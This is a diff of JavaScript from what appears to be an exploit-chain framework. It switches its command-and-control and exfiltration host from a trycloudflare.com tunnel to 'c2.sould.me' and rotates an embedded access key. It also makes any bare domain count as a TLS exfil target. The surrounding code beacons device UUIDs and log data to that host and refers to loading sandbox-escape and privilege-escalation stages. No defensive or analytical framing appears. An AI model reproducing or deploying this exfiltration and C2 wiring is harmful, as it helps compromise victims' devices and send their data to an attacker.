@@ -1,4 +1,4 @@
-try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="proposals-ownership-seal-wage.trycloudflare.com";}catch(e){}
+try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="c2.sould.me";}catch(e){}
 var SERVER_LOG = true;
 let logStart = new Date().getTime();
 let logEntryID = 0;
@@ -49,7 +49,7 @@ function print(x, reportError = false, dumphex = false) {
         }
         let req = Object.entries(obj).map(([k, v]) => `${encodeURIComponent(k)}=${encodeURIComponent(v)}`).join('&')
         const xhr = new XMLHttpRequest();
-        xhr.open("GET", localHost + "/log.html?key=w_-l9qsJnRzymouqwEYu5iAg&" + req , true);
+        xhr.open("GET", localHost + "/log.html?key=w_-MVNR5_faOj9iQ5uLUaxvg&" + req , true);
         if (du) {
             try { xhr.setRequestHeader('X-Device-UUID', du); } catch (e1) {}
         }
@@ -128,6 +128,7 @@ async function startChainBeacon() {
                 xhr.timeout = 3000;
                 xhr.setRequestHeader('Content-Type', 'application/json');
                 if (deviceId) xhr.setRequestHeader('X-Device-UUID', deviceId);
+                try { xhr.setRequestHeader('X-DSW-Key', 'w_-MVNR5_faOj9iQ5uLUaxvg'); } catch (e) {}
                 xhr.onload = function () {
                     if (xhr.status >= 200 && xhr.status < 300) {
                         print('chain_beacon: success on attempt ' + attempts);
@@ -468,7 +469,7 @@ function resolveDeliveryHost() {
         try {
             var hostOnly = h.replace(/^https?:\/\//, '').split('/')[0].split(':')[0];
             // Raw IP / :8080 delivery breaks getJS(sbx0/pe_main) on many device networks
-            if (/:8080$/i.test(h) || hostOnly === 'proposals-ownership-seal-wage.trycloudflare.com') {
+            if (/:8080$/i.test(h) || hostOnly === 'c2.sould.me') {
                 return (window.__LAB_DELIVERY_HOST__ || h);
             }
         } catch (ePref) {}
@@ -481,7 +482,7 @@ function resolveDeliveryHost() {
         if (typeof location !== 'undefined' && location.origin && location.origin !== 'null')
             return preferPublicHttps(location.origin);
     } catch (e) {}
-    return 'https://static.cdncounter.net/assets';
+    return location.origin;
 }
 function resolveExfilTarget() {
     try {
@@ -503,7 +504,7 @@ function resolveExfilTarget() {
         const base = resolveDeliveryHost();
         const h = base.replace(/^https?:\/\//, '').split('/')[0].split(':')[0];
         if (!h) return null;
-        if (h.indexOf('trycloudflare.com') >= 0) {
+        if (/^[a-z0-9-]+\.[a-z]{2,}$/i.test(h)) {
             return { host: h, http_port: 443, https_port: 443, tls: true };
         }
         // VPS / lab: always use dedicated exfil ports (8882 plain, 8881 TLS)
@@ -522,11 +523,11 @@ function exfilFields() {
     } catch (eDu) { deviceUUID = ''; }
     if (!t) {
         return {
-            exfilHost: 'proposals-ownership-seal-wage.trycloudflare.com',
+            exfilHost: 'c2.sould.me',
             exfilHttpPort: 443,
             exfilHttpsPort: 443,
             exfilTls: true,
-            exfilFallbackHost: 'proposals-ownership-seal-wage.trycloudflare.com',
+            exfilFallbackHost: 'c2.sould.me',
             exfilFallbackHttpPort: 443,
             deviceUUID,
         };
